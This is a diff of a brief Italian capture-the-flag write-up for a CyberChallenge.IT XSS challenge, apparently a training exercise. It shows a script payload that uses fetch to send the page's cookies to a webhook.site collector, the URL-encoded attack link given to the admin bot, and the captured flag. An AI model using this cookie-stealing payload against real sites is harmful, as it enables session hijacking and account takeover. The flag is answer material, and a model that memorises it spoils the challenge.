@@ -1,10 +1,9 @@
-Vedo che il sito è vulnerabile a XSS mettendo nella sezione della richiesta un tag <script></script>
-allora mando una richiesta per vedere se riesco a sfruttare la vulnerabilità: <script>alert(2)</script>
+Vedo che il sito è vulnerabile a XSS mettendo nella sezione della richiesta un tag <script></script> allora mando una richiesta per vedere se riesco a sfruttare la vulnerabilità: <script>alert(2)</script>
 
 Funziona allora mi mando un pingback
 <script>fetch("https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb/"+document.cookie)</script>
 
-Faccio esegure al report che è cliccato dall'admin: http://xss1.challs.cyberchallenge.it/?html=%3Cscript%3Efetch%28%22https%3A%2F%2Fwebhook.site%2F86fb9b24-0a21-43f7-a5af-2a054e6cb9fb%2F%22%2Bdocument.cookie%29%3C%2Fscript%3E
+Faccio eseguire al report che è cliccato dall'admin: http://xss1.challs.cyberchallenge.it/?html=%3Cscript%3Efetch%28%22https%3A%2F%2Fwebhook.site%2F86fb9b24-0a21-43f7-a5af-2a054e6cb9fb%2F%22%2Bdocument.cookie%29%3C%2Fscript%3E
 In questo modo mi rubo la flag e la decodo con cyberchef:
 CCIT%7B7311ae0320a30749dcfc953327a5a355%7D
 
